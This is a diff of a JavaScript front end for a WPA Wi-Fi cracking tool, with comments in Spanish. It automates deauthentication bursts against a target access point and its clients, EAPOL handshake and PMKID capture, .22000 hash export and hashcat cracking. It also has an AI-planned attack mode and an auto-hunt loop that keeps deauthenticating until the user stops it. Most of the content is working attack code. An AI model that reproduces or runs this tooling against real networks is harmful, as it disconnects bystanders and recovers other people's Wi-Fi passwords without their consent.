-    // universal es trigger_handshake (dos radios, sin clientes, sin deauth);
-    // deauth_burst sigue contando cuando el RT3070 está en WinUSB.
+    // M-15: herramienta generadora de tráfico ÚTIL en este HW. trigger_handshake
+    // está RETIRADO (fabrica una clave y su M2 no sirve): la vía real es deauth
+    // a un cliente REAL detectado, y con AIC8800 sola el handshake de 1 paso.
     // E0-30: solo cuenta deauth a cliente REAL. trigger_handshake falsifica
     // la clave y produce un M2 inútil, así que no puede ser la acción válida.
     const hasDiag = () => steps.some(s => ['verify_channel_rf', 'detect_clients'].includes(String((s && s.name) || '')));
@@ -1725,8 +1957,9 @@ window.iaAttack = async function () {
     // FIX 2026-11-27: sin BSSID válido NO se pueden añadir pasos que lo exigen
     // (verify_channel_rf/detect_clients/profile_target → "BSSID inválido" y
     // el plan entero se rechazaba). En ese caso solo se ofrecen pasos sin BSSID.
-    const bssidOk = /^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$/.test(String(bssid || ''));
-    if (steps.length < 3 || !hasAction() || (!material && !hasDiag())) {
+    // 2026-12-03: con AIC8800 sola NO se añade plan de diagnóstico: no hay
+    // monitor que diagnosticar; su plan de 1 paso ya es la vía medida.
+    if (!aicOnly && (steps.length < 3 || !hasAction() || (!material && !hasDiag()))) {
       const have = new Set(steps.map(s => String((s && s.name) || '')));
       const minimal = (material
         ? [
@@ -1773,6 +2006,25 @@ window.iaAttack = async function () {
       maxSteps: (window.IA_CONFIG && window.IA_CONFIG.maxSteps) || IA_MAX_STEPS,
       mapArgs: (name, a, i, total) => {
         const args = a;
+        // 2026-12-03: gate de RX. Sin radio monitor o con RX muerta
+        // (verify_channel_rf.rx_alive=false; medido en AIC8800D80) los pasos de
+        // captura/deauth no pueden funcionar: se omiten con motivo honesto en
+        // vez de fallar en bucle o transmitir a ciegas.
+        const MONITOR_STEPS = ['activate_monitor', 'capture_packets', 'detect_clients', 'deauth_burst', 'restore_managed', 'usb_raw_rx'];
+        if (MONITOR_STEPS.includes(name)) {
+          if (!ctx.guid) {
+            log(`[IA] Paso ${i + 1}/${total} omitido (${name}): sin adaptador con modo monitor.`, 'warn');
+            return null;
+          }
+          if (ctxDiag.rxAlive === false) {
+            log(`[IA] Paso ${i + 1}/${total} omitido (${name}): RX muerta en monitor (0 tramas); no se transmite a ciegas.`, 'warn');
+            return null;
+          }
+        }
+        if (name === 'deauth_burst' && ctxDiag.rxAlive === false) {
+          log(`[IA] Paso ${i + 1}/${total} omitido (deauth_burst): RX muerta en monitor; no se transmite a ciegas.`, 'warn');
+          return null;
+        }
         if (['activate_monitor', 'capture_packets', 'restore_managed'].includes(name) && ctx.guid &&
             (!args.iface_guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.iface_guid)))) {
           args.iface_guid = ctx.guid; log(`[IA] GUID real inyectado en ${name}.`, 'info');
@@ -1840,7 +2092,6 @@ window.iaAttack = async function () {
       },
       execute: async (name, args) => {
         if (name === 'deauth_burst') return await window.iaDeauthBurst(args);
-        if (name === 'trigger_handshake') return await window.iaTriggerHandshake(args);
         if (name === 'pmkid_probe') return await window.iaPmkidProbe(args);
         return await window.iaExecuteTool(name, args);
       },
@@ -1871,7 +2122,16 @@ window.iaAttack = async function () {
         }
         if (name === 'inspect_hash' && Number(result && result.total || 0) > 0) ctxPaths.hashOk = true;
         // P0: guardar diagnóstico en tiempo real para decidir el resto del plan.
-        if (name === 'verify_channel_rf' && result) ctxDiag.rf = String(result);
+        if (name === 'verify_channel_rf' && result) {
+          ctxDiag.rf = JSON.stringify(result);
+          ctxDiag.rxAlive = result.rx_alive === true;
+          if (ctxDiag.rxAlive === false) {
+            log('[IA] RX muerta en monitor: 0 tramas (no es un problema de canal). Se omiten captura/deauth/USB RX. ' +
+                'Con AIC8800D80 usa aic_handshake; con RT3070 revisa el cableado/reboot.', 'warn');
+          } else if (Number(result.target_hits || 0) === 0) {
+            log('[IA] RX viva pero 0 beacons del objetivo: AP en otro canal/banda. No se deautentica a ciegas.', 'warn');
+          }
+        }
         if (name === 'detect_clients' && result && Array.isArray(result.clients)) {
           ctxDiag.clients = result.clients.slice();
           if (!result.clients.length && /PROBE-REQ|5 GHz|5GHz/i.test(String(result.message || ''))) {
@@ -1885,6 +2145,16 @@ window.iaAttack = async function () {
         if (name === 'detect_adapters' && result && Array.isArray(result.adapters)) {
           const ad = window.uifipillPickRoles(result.adapters).monitor;
           if (ad) ctx.guid = ad.guid;
+        }
+      },
+      onError: async (name, err) => {
+        // 2026-12-03: si detect_clients falla, antes `ctxDiag.clients` quedaba
+        // en null y el deauth corría a ciegas. Ahora se marca como "sin
+        // medición" y se omite el deauth (mapArgs solo lo permite con 0
+        // clientes medidos o con rx confirmada).
+        if (name === 'detect_clients') {
+          ctxDiag.clients = [];
+          log('[IA] detect_clients falló (' + err + '): se omite el deauth ciego.', 'warn');
         }
       },
     });
@@ -1910,7 +2180,7 @@ window.iaAttack = async function () {
     await restoreRadioAfterAttack();
     // Auto-caza EAPOL también en Modo IA: sigue desautenticando en bucle.
     if (!window._simpleStop) {
-      const startedIA = window.maybeStartAutoHunt(bssid, ssid, ch);
+      const startedIA = await window.maybeStartAutoHunt(bssid, ssid, ch);
       if (startedIA) log('[auto-caza] Modo IA → cazador en bucle sigue deauth + watcher EAPOL.', 'ok');
     } else resumeHunterIfPaused();
     log('Modo IA finalizado.', 'warn');
@@ -1963,30 +2233,32 @@ window.iaDeauthBurst = async function (args) {
   // en este catch, que solo logueaba, y la ráfaga seguía en canal equivocado.
   let vrOk = true;
   try {
-    const vr = await window.__invoke('verify_channel_rf', { guid: ad.guid, secs: 3, bssid });
-    log('[deauth] verificación RF: ' + vr, 'info');
-    const m = String(vr).match(/canal dominante: (\d+)/);
-    const dom = m ? parseInt(m[1]) : null;
-    const t = String(vr).match(/beacons objetivo: (\S+)/);
-    const hits = t && t[1] !== 'n/d' ? parseInt(t[1]) : null;
+    const vr = window.channelVerify(await window.__invoke('verify_channel_rf', { guid: ad.guid, secs: 3, bssid }));
+    log('[deauth] verificación RF: ' + vr.message, 'info');
+    if (!vr.success) {
+      vrOk = false;
+      throw new Error('no se pudo verificar RX: ' + vr.message);
+    }
+    // 0 tramas NO es un canal equivocado: es una radio que no entrega 802.11
+    // en monitor. Antes se seguía transmitiendo y se culpaba al canal.
+    if (!vr.rx_alive) {
+      vrOk = false;
+      throw new Error('monitor RX 0 tramas: la radio no entrega 802.11 en monitor. ' +
+        'Conecta un RT73 o usa el panel AIC8800D80 (Handshake 1 paso). Abortando TX.');
+    }
+    const dom = vr.dominant;
+    const hits = vr.target_hits;
     // FIX 2026-11-27: los BEACONS DEL OBJETIVO son la prueba fiable del canal.
     // El "canal dominante" se calcula de TODOS los beacons capturados y puede
     // estar dominado por un AP vecino (o por IEs mal parseados) → antes daba
     // CH48/CH184 y el cazador abortaba CADA ciclo sin transmitir nunca.
     // Regla: si vemos beacons del objetivo (hits > 0), el canal está bien,
-    // aunque el canal dominante sea otro. Solo se aborta si NO hay beacons
-    // del objetivo (AP ausente) o si el dominante es un 2.4 GHz válido (1..14)
-    // distinto Y no hay ni un beacon objetivo.
-    const domValid2g = dom !== null && dom >= 1 && dom <= 14;
-    if (hits !== null && hits === 0) {
+    // aunque el canal dominante sea otro.
+    if (hits === 0) {
       vrOk = false;
       throw new Error('el AP objetivo no emite beacons → no está en este canal. Abortando TX.');
     }
-    if (hits === null && domValid2g && dom !== ch) {
-      vrOk = false;
-      throw new Error('canal RF real es CH' + dom + ', no CH' + ch + ' → 0 EAPOL seguro. Abortando TX.');
-    }
-    if (hits !== null && hits > 0) {
+    if (hits > 0) {
       log('[deauth] ' + hits + ' beacon(es) del objetivo vistos en CH' + ch + ' → canal confirmado (dominante CH' + dom + ' ignorado, es ruido).', 'ok');
     }
   } catch (e) {
@@ -1994,7 +2266,10 @@ window.iaDeauthBurst = async function (args) {
     log('[deauth] verify_channel_rf: ' + e, 'warn');
   }
   const daMac = da && String(da).length === 17 ? String(da).toUpperCase() : null;
-  const useAicDeauth = !!daMac; // FIX (antena actual = AIC8800D80): TX dirigido vía aic_deauth
+  // El AIC solo transmite por WinUSB. Antes se asumía "antena actual = AIC" y
+  // TODO deauth dirigido iba a `aic_deauth`: en un setup RT3070+RT73 (sin AIC)
+  // eso rompía el flujo. Ahora se decide con el hardware REAL detectado.
+  const useAicDeauth = !!daMac && window.uifipillIsAic(roles.any);
   // Fix 2026-11-30 (cazador): el monitor ya va a la radio libre (RT73). Si el
   // RT3070 sigue en netr28ux NO hay TX: se prepara UNA vez (netr28ux→WinUSB,
   // UAC; sin kick FIRMWARE(8)) y se re-verifica de verdad con usb_raw_status.
@@ -2058,7 +2333,9 @@ window.iaDeauthBurst = async function (args) {
     await new Promise(res => setTimeout(res, 1500));
   }
   if (useAicDeauth) {
-    const de = await window.__invoke('aic_deauth', { bssid, freq: ch >= 36 ? (5180 + (ch - 36) * 5) : (2407 + ch * 5), client: daMac, floodSecs: 2, reason: 7, tailSecs: 3 });
+    const freq = window.channelToFreqMhz(ch);
+    if (!freq) throw new Error('canal ' + ch + ' sin frecuencia válida para el TX AIC');
+    const de = await window.__invoke('aic_deauth', { bssid, freq, client: daMac, floodSecs: 2, reason: 7, tailSecs: 3 });
     const deOk = !!(de && de.success);
     log('[deauth] ' + (de && de.message || 'sin respuesta'), deOk ? 'ok' : 'error');
     passes = 1;
@@ -2087,30 +2364,11 @@ window.iaDeauthBurst = async function (args) {
   } finally { window._deauthRunning = false; }
 };
 
-// ── E0-24 fase C: auto-gatillo M1/M2 para APs sin clientes ──────────────────
-window.iaTriggerHandshake = async function (args) {
-  const bssid = String(args.bssid || '').toUpperCase();
-  const ssid = String(args.ssid || '').trim();
-  if (!bssid || !ssid) throw new Error('gatillo sin BSSID/SSID');
-  const probe = await window.__invoke('wifi_probe_trigger', {
-    ssid, bssid, channel: args.channel || null, duration_seconds: 15,
-  });
-  if (!(probe && probe.success && probe.output_file)) {
-    throw new Error((probe && probe.message) || 'auto-gatillo: sin captura EAPOL');
-  }
-  log('[gatillo] ' + probe.message, 'info');
-  const conv = await window.__invoke('convert_ethernet_eapol', {
-    pcapPath: probe.output_file, ssid, bssid,
-  });
-  if (!(conv && conv.success)) throw new Error((conv && conv.message) || 'conversión EAPOL falló');
-  return {
-    success: true,
-    output_file: conv.output_file,
-    pcapng: probe.output_file,
-    hashes: conv.hashes,
-    message: '⚡ .22000 válido con ' + conv.hashes + ' handshake(s): ' + conv.output_file,
-  };
-};
+// ── RETIRADO 2026-12-03: auto-gatillo M1/M2 (wifi_probe_trigger) ────────────
+// Fabricaba un cliente con clave inventada → su M2 no es crackeable. El
+// comando `wifi_probe_trigger` ya no está registrado en el backend. La vía
+// medida para un AP sin clientes es deauth a un cliente REAL o, con AIC8800D80,
+// `window.runAicHandshake` (aic_handshake: deauth + EAPOL + crack en 1 paso).
 
 // ── E0-25: provocar PMKID con Association Request fabricada (RT3070) ────────
 window.iaPmkidProbe = async function (args) {
@@ -2389,7 +2647,8 @@ async function washModeHint() {
     if (!guid) {
       const rep = await window.__invoke('detect_adapters');
       const ads = rep?.adapters || [];
-      const cap = window.uifipillPickRoles(ads).monitor || ads[0];
+      const roles = window.uifipillPickRoles(ads);
+      const cap = roles.monitor || roles.any;
       guid = (cap && cap.guid) || '';
     }
     if (!guid) return;
@@ -2833,6 +3092,18 @@ window.startAutoAttack = async function () {
   const clean9 = bssid.replace(/:/g, '');
   const essid9 = targetSsid();
 
+  // 2026-12-03: con AIC8800D80 sola no hay modo monitor (0 tramas, medido
+  // 2026-11-27). El Auto-Ataque de WSL/Npcap no puede capturar: se delega al
+  // flujo de 1 paso (simpleAttack → aic_handshake) en vez de fallar en el paso 3.
+  try {
+    const repA = await window.__invoke('detect_adapters');
+    const rolesA = window.uifipillPickRoles((repA && repA.adapters) || []);
+    if (!rolesA.monitor && window.uifipillIsAic(rolesA.any)) {
+      log('[auto] Única radio = AIC8800D80 (sin monitor): se delega al handshake de 1 paso (Atacar).', 'warn');
+      return await window.simpleAttack();
+    }
+  } catch (e) { log('[auto] sonda de adaptadores: ' + e, 'warn'); }
+
   // ── Detección WSL HONESTA: 3 niveles, con fallback a ruta nativa ──
   // 1) binario wsl  2) distro WSL2 arranca  3) iface wlan0 presente.
   // Solo `wsl --version` da falsos positivos (WSL instalado, distro no).
@@ -3131,11 +3402,22 @@ window.setAutoHunt = function (on) {
     ? 'Auto-caza EAPOL ACTIVADA: tras atacar, el cazador seguirá en bucle buscando EAPOL.'
     : 'Auto-caza EAPOL desactivada: el cazador no se reanudará tras el ataque.', 'warn');
 };
-window.maybeStartAutoHunt = function (bssid, ssid, channel) {
+window.maybeStartAutoHunt = async function (bssid, ssid, channel) {
   if (!window._autoHunt || !bssid) return false;
   if (window._hunterActive) return false; // ya está cazando: no reiniciar
-  try { startHunter(bssid, ssid || '', channel || 0); return true; }
-  catch (e) { log('[auto-caza] no se pudo iniciar: ' + e, 'warn'); return false; }
+  try {
+    const rep = await window.__invoke('detect_adapters');
+    const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
+    if (!roles.monitor) {
+      // Sin monitor el cazador no puede capturar/deauth; con AIC ya se intentó
+      // el handshake de 1 paso, así que repetirlo en bucle no aporta nada.
+      log('[auto-caza] sin radio monitor (' + (roles.monitorReason || 'sin modo monitor') +
+          '): no se lanza el bucle. Con AIC8800D80 usa el panel «Handshake + crack (1 paso)».', 'warn');
+      return false;
+    }
+    startHunter(bssid, ssid || '', channel || 0);
+    return true;
+  } catch (e) { log('[auto-caza] no se pudo iniciar: ' + e, 'warn'); return false; }
 };
 
 // ── Ataque simple (UI: logs + Atacar/Detener) ───────────────────────────
@@ -3276,10 +3558,13 @@ window.simpleAttack = async function () {
     } else {
       // 3) Adaptador + monitor + captura nativa (Npcap)
       setStage('Buscando adaptador con modo monitor…', 18);
+      let aicOnly = false;
       try {
         const rep = await window.__invoke('detect_adapters');
         const adapters = (rep && rep.adapters) || [];
-        const ad = window.uifipillPickRoles(adapters).monitor;
+        const roles = window.uifipillPickRoles(adapters);
+        const ad = roles.monitor;
+        aicOnly = !ad && window.uifipillIsAic(roles.any);
         if (ad) {
           natGuid = ad.guid.trim();
           setStage(`Activando modo monitor (${ad.chipset || ad.name || 'adaptador'})…`, 22);
@@ -3301,6 +3586,24 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
           } catch (e) {
             log('[monitor] ' + e, 'warn');
           }
+        } else if (aicOnly) {
+          // AIC8800D80 sola: monitor Npcap = 0 tramas (medido). La vía real es
+          // `aic_handshake` (deauth + EAPOL + .22000 + hashcat, WinUSB/UAC).
+          log('[AIC] Única radio = AIC8800D80 (monitor sin RX medido). Se usa el handshake de 1 paso por WinUSB.', 'warn');
+          if (bssid && ssid && ch) {
+            setStage('Handshake AIC (deauth + EAPOL + crack)…', 30);
+            const r = await window.runAicHandshake({ bssid, ssid, channel: ch });
+            if (r && r.hash22000) {
+              hashFile = r.hash22000;
+              const uh = $('ultra-hash'); if (uh) uh.value = hashFile;
+              const cx = $('crack-hash'); if (cx) cx.value = hashFile;
+              const ih = $('insp-hash'); if (ih) ih.value = hashFile;
+            }
+            if (r && r.cracked) cracked = true;
+            if (!r || !r.success) log('[AIC] sin material en este intento (revisa el panel «AIC8800D80»).', 'warn');
+          } else {
+            log('[AIC] falta SSID o canal: el handshake de 1 paso necesita ambos (red oculta: escribe el SSID).', 'warn');
+          }
         } else {
           log('Sin adaptador con modo monitor/Npcap compatible. No se puede capturar de forma pasiva nativa.', 'warn');
           log('Sugerencia: conecta un adaptador compatible, usa la UI avanzada (USB crudo WinUSB / Npcap nativo), o proporciona un .22000/.pcap (p.ej. de Pwnagotchi).', 'info');
@@ -3313,7 +3616,7 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
       // con objetivo conocido, arranca la ráfaga de deauth (watcher concurrente
       // + parada en `eapol-detected`) y si obtuvo M1+M2 hereda su .22000.
       // Si la ráfaga falla/no hay material, sigue a la captura pasiva honesta.
-      if (bssid && !hashFile && !natPcap) {
+      if (bssid && natGuid && !hashFile && !natPcap) {
         setStage('Deauthing + capturando EAPOL (CH ' + (ch || '?') + ')…', 28);
         try {
           // FIX 2026-11-26: detectar el CLIENTE REAL y usar deauth DIRIGIDO.
@@ -3335,7 +3638,7 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
               log('[deauth-atacar] ' + ((cs && cs.message) || 'sin clientes') + ' → deauth BROADCAST (fallback).', 'warn');
             }
           } catch (e) { log('[deauth-atacar] detect_clients: ' + e + ' → broadcast', 'warn'); }
-          const burst = await window.iaDeauthBurst({ bssid, channel: ch, target_mac: targetMac, _hunter: false, sustained: false, watch_secs: 90 });
+          const burst = await window.iaDeauthBurst({ bssid, ssid, channel: ch, target_mac: targetMac, _hunter: false, sustained: false, watch_secs: 90 });
           log('[deauth-atacar] ' + ((burst && burst.message) || 'sin resultado'), burst && burst.success ? 'ok' : 'warn');
           if (burst && burst.success && burst.output_file) {
             hashFile = burst.output_file;
@@ -3389,7 +3692,8 @@ const cap = await window.__invoke('native_capture', { ifaceGuid: natGuid, durati
     if (window._simpleStop) throw new Error('cancelado');
 
     // 5) Crack (plan dirigido real, bg, cancelable)
-    if (hashFile) {
+    if (cracked && hashFile) log('[crack] omitido: el handshake AIC ya obtuvo y crackeó el material.', 'ok');
+    if (hashFile && !cracked) {
       try {
         const s = await window.__invoke('inspect_hash', { hashPath: hashFile });
         log(`[inspect] total=${s.total} PMKID=${s.pmkid} challenge=${s.challenge} authorized=${s.authorized} ESSID=${(s.essids||[]).join(',')||'?'}`, 'info');
@@ -3420,7 +3724,7 @@ const r = await window.__invoke('crack_plan_run_bg', { hashFile, ssid: ssid || '
         }
       } catch (e) { log('[crack] ' + e, 'error'); }
       if (currentAttackId === 'crack_plan') currentAttackId = null;
-    } else {
+    } else if (!cracked) {
       log('Sin hash crackeable: no se ejecuta el crack. Requisitos: captura con PMKID/handshake en el canal del AP (o proporciona un .22000/.pcap, p.ej. de Pwnagotchi).', 'warn');
       if (ssid) {
         try {
@@ -3454,7 +3758,7 @@ const r = await window.__invoke('crack_plan_run_bg', { hashFile, ssid: ssid || '
     // Auto-caza EAPOL: tras el ataque (si no se capturó clave), sigue en bucle
     // DESAUTENTICANDO y buscando EAPOL hasta que el usuario pulse Detener.
     if (!cracked && !stopped) {
-      const started = window.maybeStartAutoHunt(bssid, ssid, ch);
+      const started = await window.maybeStartAutoHunt(bssid, ssid, ch);
       if (started) log('[auto-caza] cazador en bucle: sigue intentando deauth + watcher EAPOL.', 'ok');
     } else resumeHunterIfPaused();
     log(cracked ? '✅ Ataque finalizado: clave encontrada (ver logs/.cracked).' : (stopped ? '⏹ Ataque detenido.' : 'Ataque finalizado. Revisa los logs: captura/hash/candidatas determinan el resultado.'), cracked ? 'ok' : 'warn');
@@ -4505,6 +4809,39 @@ window.aicDeauth = async function () {
   } catch (e) {
     set('❌ ' + e);
     log('[aic] deauth: ' + e, 'error');
+    return false;
+  }
+};
+window.aicHandshake = async function () {
+  const out = $('aic-result');
+  const set = (m) => { if (out) out.textContent = m; };
+  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
+  const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
+  const freq = parseInt(($('aic-freq') || {}).value, 10) || 5180;
+  const client = (($('aic-client') || {}).value || '').trim();
+  const confirm = !!($('aic-confirm') || {}).checked;
+  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
+  if (!confirm) { set('⚠️ Marca la confirmación para proceder.'); return false; }
+  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
+  if (!ssid) { set('❌ SSID obligatorio para generar el .22000 (red oculta: escríbelo).'); return false; }
+  if (client && !macRe.test(client)) { set('❌ Cliente: MAC válida o vacío (vacío = descubre el cliente solo).'); return false; }
+  set('Handshake AIC en un paso: deauth + captura + .22000 + hashcat. Acepta UAC; puede tardar minutos.');
+  log('[aic] handshake 1 paso: ' + bssid + ' ' + freq + 'MHz ssid="' + ssid + '" client=' + (client || '(auto)'), 'warn');
+  try {
+    const r = await window.__invoke('aic_handshake', {
+      bssid, freq, ssid, client: client || null,
+      count: 8, scanSecs: 10, observeSecs: 15,
+    });
+    const lines = [r.message || ''];
+    if (r.pcap) lines.push('pcap: ' + r.pcap);
+    if (r.hash22000) lines.push('hash: ' + r.hash22000);
+    if (r.cracked) lines.push('.cracked: ' + r.cracked);
+    set((r.success ? '✅ ' : '⚠️ ') + lines.join('\n'));
+    log('[aic] ' + (r.message || 'sin mensaje'), r.success ? 'ok' : 'warn');
+    return !!r.success;
+  } catch (e) {
+    set('❌ ' + e);
+    log('[aic] handshake: ' + e, 'error');
     return false;
   }
 };
